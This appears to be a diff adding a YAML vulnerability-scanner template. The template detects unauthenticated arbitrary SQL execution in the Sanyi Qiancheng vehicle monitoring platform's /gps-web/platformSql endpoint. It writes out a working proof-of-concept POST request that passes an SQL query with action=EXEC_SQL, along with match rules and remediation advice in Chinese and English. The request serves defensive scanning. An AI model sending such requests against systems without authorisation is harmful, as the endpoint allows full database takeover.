@@ -1,0 +1,61 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-cms-sanyi-platformsql-sqli
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /gps-web/platformSql
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: 'action=EXEC_SQL&params=SELECT schema_name FROM information_schema.schemata'
+    AdditionalParams: ''
+    Remark: platformSql 直接执行任意 SQL，用 information_schema 查询结果验证
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: information_schema
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 90
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: '9.8'
+Fingerprint: 三一谦成车辆监控
+Lang: [java]
+Tags: [sqli]
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 三一谦成车辆监控服务平台 gps-web/platformSql 任意 SQL 执行
+    Description: |
+      杭州三一谦成车辆监控服务平台 /gps-web/platformSql 接口未鉴权且 action=EXEC_SQL 时
+      直接执行 params 传入的任意 SQL 语句，等同于数据库完全接管。
+      判定依据（查询结果回显）：payload 查询 information_schema.schemata，只有响应包含
+      information_schema 库名才判定漏洞，普通页面不会返回该串，误报率极低。
+      已知边界：仅判定可执行只读 SELECT；实际漏洞可增删改数据，危害更高。
+    Solution: |
+      移除 EXEC_SQL 类调试接口或加强鉴权；数据库账号最小权限。
+  en:
+    Name: Sanyi Qiancheng Vehicle Monitoring Platform gps-web/platformSql Arbitrary SQL Execution
+    Description: |
+      The unauthenticated /gps-web/platformSql endpoint of the Sanyi Qiancheng vehicle monitoring
+      platform executes arbitrary SQL passed in params when action=EXEC_SQL, equivalent to full
+      database takeover.
+      Detection (query result echo): the payload queries information_schema.schemata; a hit requires
+      the information_schema name in the response, which normal pages never return.
+      Known limits: only a read-only SELECT is verified; the underlying flaw also allows data
+      modification.
+    Solution: |
+      Remove or lock down EXEC_SQL debug endpoints; apply least privilege to the DB account.
